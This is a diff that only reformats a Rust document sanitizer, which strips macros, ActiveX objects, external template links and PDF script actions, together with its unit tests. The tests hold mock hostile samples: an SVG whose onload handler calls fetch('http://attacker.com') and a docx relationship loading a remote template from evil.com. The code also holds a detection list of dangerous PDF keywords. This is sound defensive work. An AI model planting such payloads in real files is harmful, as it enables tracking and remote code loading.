@@ -31,7 +31,10 @@ pub struct CdrSanitizer;
 
 impl CdrSanitizer {
     /// Disarm and sanitize an in-memory document based on its file extension or magic bytes.
-    pub fn sanitize_document(file_name: &str, data: &[u8]) -> Result<(Vec<u8>, CdrReport), PolicyError> {
+    pub fn sanitize_document(
+        file_name: &str,
+        data: &[u8],
+    ) -> Result<(Vec<u8>, CdrReport), PolicyError> {
         let lower = file_name.to_ascii_lowercase();
 
         if lower.ends_with(".docx")
@@ -64,7 +67,10 @@ impl CdrSanitizer {
     }
 
     /// Disarm Microsoft Office OpenXML documents (stripping VBA macros, ActiveX, and external web bugs).
-    pub fn sanitize_ooxml(file_name: &str, data: &[u8]) -> Result<(Vec<u8>, CdrReport), PolicyError> {
+    pub fn sanitize_ooxml(
+        file_name: &str,
+        data: &[u8],
+    ) -> Result<(Vec<u8>, CdrReport), PolicyError> {
         let cursor = Cursor::new(data);
         let mut zip_in = ZipArchive::new(cursor).map_err(|e| {
             PolicyError::SanitizationError(format!("Corrupt OOXML archive in {}: {}", file_name, e))
@@ -91,7 +97,8 @@ impl CdrSanitizer {
                 threats.push(SanitizedThreat {
                     threat_type: "VBA Macro Project".to_string(),
                     target_element: entry_name.clone(),
-                    description: "Removed weaponizable VBA macro payload from Office document".to_string(),
+                    description: "Removed weaponizable VBA macro payload from Office document"
+                        .to_string(),
                 });
                 continue;
             }
@@ -104,14 +111,18 @@ impl CdrSanitizer {
                 threats.push(SanitizedThreat {
                     threat_type: "ActiveX / OLE Object".to_string(),
                     target_element: entry_name.clone(),
-                    description: "Removed ActiveX control or arbitrary binary OLE embedding".to_string(),
+                    description: "Removed ActiveX control or arbitrary binary OLE embedding"
+                        .to_string(),
                 });
                 continue;
             }
 
             let mut content = Vec::with_capacity(file.size() as usize);
             file.read_to_end(&mut content).map_err(|e| {
-                PolicyError::SanitizationError(format!("Failed to decompress entry {}: {}", entry_name, e))
+                PolicyError::SanitizationError(format!(
+                    "Failed to decompress entry {}: {}",
+                    entry_name, e
+                ))
             })?;
 
             // Threat 3: Content Types referencing macros
@@ -123,7 +134,9 @@ impl CdrSanitizer {
                     threats.push(SanitizedThreat {
                         threat_type: "Macro ContentType Header".to_string(),
                         target_element: entry_name.clone(),
-                        description: "Stripped macro and ActiveX overrides from [Content_Types].xml".to_string(),
+                        description:
+                            "Stripped macro and ActiveX overrides from [Content_Types].xml"
+                                .to_string(),
                     });
                 }
             }
@@ -138,14 +151,17 @@ impl CdrSanitizer {
                         threats.push(SanitizedThreat {
                             threat_type: "External WebBug / Remote Template".to_string(),
                             target_element: entry_name.clone(),
-                            description: format!("Disarmed {} external relationship web-bug link(s)", count),
+                            description: format!(
+                                "Disarmed {} external relationship web-bug link(s)",
+                                count
+                            ),
                         });
                     }
                 }
             }
 
-            let options = SimpleFileOptions::default()
-                .compression_method(zip::CompressionMethod::Deflated);
+            let options =
+                SimpleFileOptions::default().compression_method(zip::CompressionMethod::Deflated);
 
             zip_out.start_file(entry_name, options).map_err(|e| {
                 PolicyError::SanitizationError(format!("Failed to write OOXML entry: {}", e))
@@ -195,7 +211,11 @@ impl CdrSanitizer {
             (b"/JavaScript", b"/Neutralizd", "PDF JavaScript Action"), // 11 bytes
             (b"/JS ", b"/N0 ", "PDF Inline Script (JS)"),              // 4 bytes
             (b"/Launch", b"/Nlaunc", "PDF External Launch Action"),    // 7 bytes
-            (b"/EmbeddedFiles", b"/Nembeddedfile", "PDF Hidden Embedded Files"), // 14 bytes
+            (
+                b"/EmbeddedFiles",
+                b"/Nembeddedfile",
+                "PDF Hidden Embedded Files",
+            ), // 14 bytes
             (b"/SubmitForm", b"/Nsubmitfor", "PDF Form Data Exfiltration"), // 11 bytes
             (b"/ImportData", b"/Nimportdat", "PDF Dynamic Form Import"), // 11 bytes
         ];
@@ -350,7 +370,10 @@ impl CdrSanitizer {
             if line.contains("TargetMode=\"External\"") {
                 count += 1;
                 // Disarm by turning Target into safe localhost dummy
-                let neutralized = line.replace("TargetMode=\"External\"", "TargetMode=\"Internal\" Target=\"#\"");
+                let neutralized = line.replace(
+                    "TargetMode=\"External\"",
+                    "TargetMode=\"Internal\" Target=\"#\"",
+                );
                 result.push_str(&neutralized);
             } else {
                 result.push_str(line);
@@ -385,7 +408,8 @@ mod tests {
     #[test]
     fn test_disarm_svg_scripts_and_events() {
         let malicious_svg = r#"<svg><script>alert('pwn')</script><circle onload="fetch('http://attacker.com')" cx="10" cy="10" r="5"/><a href="javascript:doEvil()">click</a></svg>"#;
-        let (clean_bytes, report) = CdrSanitizer::sanitize_svg("vector.svg", malicious_svg.as_bytes()).unwrap();
+        let (clean_bytes, report) =
+            CdrSanitizer::sanitize_svg("vector.svg", malicious_svg.as_bytes()).unwrap();
 
         assert!(report.disarmed);
         let clean_str = String::from_utf8(clean_bytes).unwrap();
@@ -401,7 +425,8 @@ mod tests {
         let mut mock_docx = Vec::new();
         {
             let mut zip = ZipWriter::new(Cursor::new(&mut mock_docx));
-            let options = SimpleFileOptions::default().compression_method(zip::CompressionMethod::Deflated);
+            let options =
+                SimpleFileOptions::default().compression_method(zip::CompressionMethod::Deflated);
 
             // Benign content
             zip.start_file("word/document.xml", options).unwrap();
@@ -412,7 +437,8 @@ mod tests {
             zip.write_all(b"MOCK_MALICIOUS_VBA_BYTECODE").unwrap();
 
             // ActiveX control
-            zip.start_file("word/activeX/activeX1.bin", options).unwrap();
+            zip.start_file("word/activeX/activeX1.bin", options)
+                .unwrap();
             zip.write_all(b"MOCK_ACTIVEX_BIN").unwrap();
 
             // Content types
@@ -420,18 +446,32 @@ mod tests {
             zip.write_all(b"<Types>\n<Override PartName=\"/word/document.xml\" ContentType=\"application/xml\"/>\n<Override PartName=\"/word/vbaProject.bin\" ContentType=\"application/vnd.ms-office.vbaProject\"/>\n</Types>").unwrap();
 
             // External rels web bug
-            zip.start_file("word/_rels/document.xml.rels", options).unwrap();
+            zip.start_file("word/_rels/document.xml.rels", options)
+                .unwrap();
             zip.write_all(b"<Relationships>\n<Relationship Id=\"rId1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate\" Target=\"http://evil.com/template.dotm\" TargetMode=\"External\"/>\n</Relationships>").unwrap();
 
             zip.finish().unwrap();
         }
 
-        let (clean_docx, report) = CdrSanitizer::sanitize_ooxml("invoice.docm", &mock_docx).unwrap();
+        let (clean_docx, report) =
+            CdrSanitizer::sanitize_ooxml("invoice.docm", &mock_docx).unwrap();
         assert!(report.disarmed);
-        assert!(report.threats.iter().any(|t| t.threat_type == "VBA Macro Project"));
-        assert!(report.threats.iter().any(|t| t.threat_type == "ActiveX / OLE Object"));
-        assert!(report.threats.iter().any(|t| t.threat_type == "Macro ContentType Header"));
-        assert!(report.threats.iter().any(|t| t.threat_type.contains("External WebBug")));
+        assert!(report
+            .threats
+            .iter()
+            .any(|t| t.threat_type == "VBA Macro Project"));
+        assert!(report
+            .threats
+            .iter()
+            .any(|t| t.threat_type == "ActiveX / OLE Object"));
+        assert!(report
+            .threats
+            .iter()
+            .any(|t| t.threat_type == "Macro ContentType Header"));
+        assert!(report
+            .threats
+            .iter()
+            .any(|t| t.threat_type.contains("External WebBug")));
 
         // Verify that the resulting clean docx is a valid ZIP with no macros
         let mut clean_zip = ZipArchive::new(Cursor::new(&clean_docx)).unwrap();
